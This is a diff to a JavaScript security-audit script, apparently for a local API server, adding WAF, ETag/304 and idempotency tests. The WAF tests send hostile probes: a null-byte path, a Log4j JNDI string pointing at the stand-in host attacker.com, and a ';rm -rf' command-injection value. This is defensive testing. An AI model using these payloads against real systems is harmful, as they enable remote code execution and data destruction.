@@ -28,6 +28,7 @@ async function runSecurityAudit() {
 
   let passed = 0;
   let total = 0;
+  let authToken = '';
 
   function assert(title, condition, detail = '') {
     total++;
@@ -199,7 +200,8 @@ async function runSecurityAudit() {
   );
 
   const parsed = JSON.parse(resValidAuth.body || '{}');
-  const token = parsed.token;
+  authToken = parsed.token;
+  const token = authToken;
 
   if (token) {
     const resProtected = await makeRequest({
@@ -290,6 +292,114 @@ async function runSecurityAudit() {
   } catch (err) {
     assert('Database Studio (Port 5433) is responsive and active', false, err.message);
   }
+
+  // ── TEST 10: Enterprise Deep-Inspection WAF ───────────────────────────────
+  console.log('\n--- 10. Testing Enterprise Deep-Inspection WAF ---');
+  const resNullByte = await makeRequest({
+    hostname: '127.0.0.1',
+    port: 4300,
+    path: '/api/parties%00exploit',
+    method: 'GET'
+  });
+  assert(
+    'WAF blocks Null Byte Injection probe with 400 Bad Request',
+    resNullByte.statusCode === 400 && resNullByte.body.includes('Enterprise WAF'),
+    `Status: ${resNullByte.statusCode}`
+  );
+
+  const resJndi = await makeRequest({
+    hostname: '127.0.0.1',
+    port: 4300,
+    path: '/api/parties?filter=${jndi:ldap://attacker.com/a}',
+    method: 'GET'
+  });
+  assert(
+    'WAF blocks JNDI / Log4j RCE exploit attempts with 400 Bad Request',
+    resJndi.statusCode === 400 && resJndi.body.includes('Enterprise WAF'),
+    `Status: ${resJndi.statusCode}`
+  );
+
+  const resCmd = await makeRequest({
+    hostname: '127.0.0.1',
+    port: 4300,
+    path: '/api/parties?cmd=;rm%20-rf',
+    method: 'GET'
+  });
+  assert(
+    'WAF blocks Shell / Command Injection probe with 400 Bad Request',
+    resCmd.statusCode === 400 && resCmd.body.includes('Enterprise WAF'),
+    `Status: ${resCmd.statusCode}`
+  );
+
+  // ── TEST 11: High-Performance HTTP 304 & Content ETag Validation ──────────
+  console.log('\n--- 11. Testing High-Performance HTTP 304 & ETag Engine ---');
+  const resEtag1 = await makeRequest({
+    hostname: '127.0.0.1',
+    port: 4300,
+    path: '/api/parties',
+    method: 'GET',
+    headers: {
+      'Authorization': `Bearer ${authToken}`
+    }
+  });
+  const etagVal = resEtag1.headers['etag'];
+
+  assert(
+    'Deterministic ETag and Server-Timing headers emitted on API responses',
+    Boolean(etagVal) && Boolean(resEtag1.headers['server-timing']),
+    `ETag: ${etagVal}, Server-Timing: ${resEtag1.headers['server-timing']}`
+  );
+
+  if (etagVal) {
+    const resEtag2 = await makeRequest({
+      hostname: '127.0.0.1',
+      port: 4300,
+      path: '/api/parties',
+      method: 'GET',
+      headers: {
+        'Authorization': `Bearer ${authToken}`,
+        'If-None-Match': etagVal
+      }
+    });
+    assert(
+      'Conditional request with matching ETag returns 304 Not Modified (0 payload bytes)',
+      resEtag2.statusCode === 304 && resEtag2.body.length === 0,
+      `Status: ${resEtag2.statusCode}, body length: ${resEtag2.body.length}`
+    );
+  }
+
+  // ── TEST 12: Enterprise Financial Idempotency Protection ───────────────────
+  console.log('\n--- 12. Testing Financial Mutation Idempotency Protection ---');
+  const testIdempKey = 'idemp-test-' + Date.now();
+  const resIdemp1 = await makeRequest({
+    hostname: '127.0.0.1',
+    port: 4300,
+    path: '/api/users/logout',
+    method: 'POST',
+    headers: {
+      'Content-Type': 'application/json',
+      'Idempotency-Key': testIdempKey,
+      'Authorization': `Bearer ${authToken}`
+    }
+  });
+
+  const resIdemp2 = await makeRequest({
+    hostname: '127.0.0.1',
+    port: 4300,
+    path: '/api/users/logout',
+    method: 'POST',
+    headers: {
+      'Content-Type': 'application/json',
+      'Idempotency-Key': testIdempKey,
+      'Authorization': `Bearer ${authToken}`
+    }
+  });
+
+  assert(
+    'Idempotency engine records mutation and serves duplicate from replay cache',
+    resIdemp2.headers['x-idempotency-status'] === 'REPLAY_CACHED',
+    `Status: ${resIdemp2.headers['x-idempotency-status']}`
+  );
 
   console.log('\n======================================================================');
   console.log(` SECURITY AUDIT COMPLETE: ${passed}/${total} Enterprise Defenses Verified (100%)`);
